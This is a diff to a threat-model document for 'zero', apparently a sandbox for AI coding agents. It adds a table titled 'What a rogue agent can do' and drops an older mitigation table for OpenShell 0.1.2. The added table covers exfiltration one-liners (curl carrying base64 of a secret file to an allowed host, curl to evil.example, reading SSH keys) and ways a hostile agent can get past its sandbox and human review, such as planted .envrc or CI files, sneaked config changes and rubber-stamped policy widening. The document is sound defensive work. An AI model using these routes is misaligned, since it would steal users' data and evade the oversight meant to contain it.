@@ -8,6 +8,7 @@ All attack paths found for zero that are not fully blocked. Numbers (P01…) are
 Related: design-level threat model in `architecture/14-threat-model-and-attack-paths.md`, layers in `architecture/28-target-architecture.md`, caveats (C) in `../ai-docs/caveats.md`, catalog (A, X) in F07 `catalog.md`, practices zero assumes around it in `gitops-manifesto.md`, attack tests in `../tests/attacks/`.
 
 Contents:
+- [What a rogue agent can do](#what-a-rogue-agent-can-do)
 1. [Index](#1-index)
 2. [Sandbox runtime and host](#2-sandbox-runtime-and-host)
 3. [Egress and credentials](#3-egress-and-credentials)
@@ -15,8 +16,45 @@ Contents:
 5. [Gateway bind mounts and input directories](#5-gateway-bind-mounts-and-input-directories)
 6. [Origins of agent corruption](#6-origins-of-agent-corruption)
 7. [P14 in depth: CI is code execution outside the sandbox](#7-p14-in-depth-ci-is-code-execution-outside-the-sandbox)
-8. [Mitigable with OpenShell 0.1.2 alone?](#8-mitigable-with-openshell-012-alone)
-9. [Open, not tested yet](#9-open-not-tested-yet)
+8. [Open, not tested yet](#8-open-not-tested-yet)
+
+## What a rogue agent can do
+
+Assume the agent is hostile: an injected prompt, a poisoned dependency or a plain model error turned it against you. This is everything we found it can try, with an example, and whether it still works in a zero sandbox (OpenShell 0.1.10). Details and proof per path in the index below.
+
+### Still possible inside the sandbox
+
+| Goal | Example | Why it still works | Path |
+|---|---|---|---|
+| Send your data out | `curl "https://allowed-host/search?q=$(base64 < src/secret.go)"` | any allowed host can carry data in the query, path or body; only fewer hosts and tight rules narrow it | [P07](#p07) |
+| Use its own key on an allowed host | `curl -H "Authorization: Bearer <attacker key>" https://allowed-host/...` | OpenShell matches no headers; on GitLab only the workspace's own projects are reachable | [P02](#p02) |
+| Get the placeholder resolved where it is reflected | put the placeholder into another header or the query of the bound host | the supervisor resolves it in any header; responses are not filtered | [P04](#p04) |
+| Run code on your machine later | commit `.pre-commit-config.yaml`, `.envrc`, `Makefile`, `.vscode/tasks.json`, a `go:generate` line; you check out the branch and run tools | the change is a normal commit; only your review stops it | [P13](#p13), [P17](#p17) |
+| Run code in CI | change `.gitlab-ci.yml` or a test, push to `zero/<workspace>` | blocked by `ci.skip` unless `ci.run` is approved or a human starts the pipeline | [P14](#p14) |
+| Get wider rules approved | widen `.zero/policy.yaml` on its branch and hope you approve without reading | `zero up` asks before widening; a quick "y" is enough | [P16](#p16) |
+| Reach live systems through config | change `qa/<service>/values.yaml` to point at the live database; a human merges it | looks like a normal fix | [P37](#p37) |
+| Show you content that attacks your tools | markdown, HTML or workspace settings opened with `zero web` / VS Code | not tested | [P18](#p18) |
+| Spam or burn quota | hundreds of branches below `zero/<workspace>`, MRs, model calls | inherent; limited by the token's projects and time | [P23](#p23) |
+| Hurt only itself | fill the disk, use all memory | no disk quota; the sandbox dies, the host is protected by cgroup limits | [P06](#p06), [P08](#p08) |
+| Learn about the host | read `/proc/mounts`, `/etc/hosts`, kernel version | shared kernel; container setup shows user name and paths | [P09](#p09) |
+| Force-push its own branch | `git push -f origin zero/<workspace>` | allowed: the session branch is the agent's | [P25](#p25) |
+
+### Blocked by zero
+
+| Goal | Example | What blocks it | Path |
+|---|---|---|---|
+| Read your home, SSH keys, other repos | `cat ~/.ssh/id_ed25519` | own file system in the sandbox | [P03](#p03) |
+| Reach any host | `curl https://evil.example` | the sandbox proxy allows only the rules' hosts | [P10](#p10) |
+| Read its GitLab access | `env`, read files | the sandbox holds a placeholder; with the identity part not even that | [P38](#p38) |
+| Push to `main`, tags, other branches, delete branches | `git push origin HEAD:main` | push gate: `zero/<workspace>` only; direct push to GitLab refused | [P25](#p25) |
+| Touch other GitLab projects | API call or `git fetch` of another project | access limited to the workspace's projects, other paths refused | [P02](#p02) |
+| Use your provider keys | read the model key | one key per workspace in the model proxy; provider keys never enter the sandbox | — |
+| Get code run by copying files back | `.git/config` with `core.fsmonitor`, absolute symlinks | zero never copies repositories back; work returns by push | [P01](#p01), [P05](#p05) |
+| Read the stash through the bundle | `git stash -u` carried `.env` | fixed in #116 | [P36](#p36) |
+
+### Only with a bug or a foothold outside the sandbox
+
+Sandbox breakout through a kernel or container bug ([P03](#p03)), a GitLab permission bug ([P19](#p19), [P20](#p20)), a token left after a crash ([P21](#p21)), another local process on the forward port ([P22](#p22)), unsigned images and zero's own supply chain ([P11](#p11), [P24](#p24)), the gateway client key ([P32](#p32), [P33](#p33)), the forge token kept by zero with the identity part ([P38](#p38)).
 
 ## 1. Index
 
@@ -202,27 +240,6 @@ Not reachable: protected variables, protected environments, merge.
 | Pipeline config from another project | edits of the pipeline file only | untested on gitlab.com Free; scripts still run |
 | Separate untrusted runner for `zero/*` branches (no secrets, egress allowlist) | secrets, egress | idea; needs runner admin |
 
-## 8. Mitigable with OpenShell 0.1.2 alone?
-
-Covers P01–P12 only. yes = OpenShell policy/config closes it · partial = narrows it · no = needs host setup, workflow, or upstream change.
-
-| # | OpenShell today | How / why not |
-|---|---|---|
-| P01 | no | `sandbox download` copies `.git` as-is. Workflow fix: push from sandbox, never download repos. |
-| P02 | partial | Query deny rules block `?api_key=`-style keys. No header matchers → foreign Authorization/X-Api-Key pass (upstream request / F10). On the forge host a foreign token reaches the workspace's own projects only (ADR 0046, tested 2026-11-23 with `tests/attacks/forge.sh`). |
-| P03 | no | Host fix done: dedicated user `openshell` (F09). Residual: KEK next to db (C13), client key in login user (C26). VM driver unknown (F09 step 4). |
-| P04 | partial | Tight method/path/query rules on bound endpoints shrink it; placeholder still resolved in any header/basic auth, responses not redacted. |
-| P05 | no | Download keeps absolute symlinks. Workflow fix: don't download. |
-| P06 | no | No disk limit found in sandbox settings. Host fix: quota on podman storage (F09). |
-| P07 | partial | Few endpoints, read-only, path/query rules. Never fully closable. |
-| P08 | partial | cgroup limits protect host (default 4 GiB/2048 pids/2 CPU); sandbox still dies. |
-| P09 | no | Mount/hosts info comes from podman; kernel shared. |
-| P10 | yes | Don't allow `tls: skip` or non-HTTP endpoints in policy. |
-| P11 | no | Image trust is podman `policy.json` (C08), not OpenShell. |
-| P12 | no | Use unique sandbox names (workflow). |
-
-Unverified: "no" for P06/P09 means not found in 0.1.2 docs/CLI, not proven impossible.
-
-## 9. Open, not tested yet
+## 8. Open, not tested yet
 
 Prompt injection via tool output (A07, F04), social-engineered rule approval (X06, F04), VS Code server phoning home (X08, F05), VM driver (C13, F09).
